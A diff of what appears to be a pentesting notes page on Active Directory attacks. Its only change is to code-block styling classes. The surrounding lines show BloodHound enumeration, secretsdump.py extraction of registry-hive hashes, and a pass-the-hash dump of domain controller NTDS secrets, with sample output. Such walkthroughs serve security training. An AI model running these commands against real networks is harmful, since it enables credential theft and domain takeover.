@@ -89,7 +89,7 @@ Possibly an easier way however is using the Python tool which can be run from an
 Unofficial ingestor made in Python requiring credentials as arguments
 {% endembed %}
 
-<pre class="language-shell-session"><code class="lang-shell-session">$ mkdir bloodhound &#x26;&#x26; cd bloodhound
+<pre class="language-shellscript"><code class="lang-shellscript">$ mkdir bloodhound &#x26;&#x26; cd bloodhound
 <strong>$ bloodhound.py -c all -d $DOMAIN -u $USERNAME -p $PASSWORD -dc $DC
 </strong>...
 $ ls
@@ -137,7 +137,7 @@ This opens up an externally listening SMB server that writes and reads files in 
 
 After all files have been received, the listener can be closed and you should find the three files inside of your local `share/` folder. These can now be used to extract credentials in the domain:
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ secretsdump.py -sam 'SAM' -security 'SECURITY' -system 'SYSTEM' LOCAL
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ secretsdump.py -sam 'SAM' -security 'SECURITY' -system 'SYSTEM' LOCAL
 </strong>
 [*] Target system bootKey: 0xdeb57b9db8977527c479bbcf66cb2ffa
 [*] Dumping local SAM hashes (uid:rid:lmhash:nthash)
@@ -166,7 +166,7 @@ In the output above, the 'local SAM hashes' section lists **local accounts** on 
 
 With administrator access to the domain controller, we can dump all secrets using `secretsdump.py` once more. This time we will pass the hash for the computer account of the domain controller:
 
-<pre class="language-shell-session"><code class="lang-shell-session"><strong>$ secretsdump.py $DOMAIN/'DC01$'@$DC -hashes :32799b70a471243cbedc8635ba218c4d -just-dc
+<pre class="language-shellscript"><code class="lang-shellscript"><strong>$ secretsdump.py $DOMAIN/'DC01$'@$DC -hashes :32799b70a471243cbedc8635ba218c4d -just-dc
 </strong>
 [*] Dumping Domain Credentials (domain\uid:rid:lmhash:nthash)
 [*] Using the DRSUAPI method to get NTDS.DIT secrets
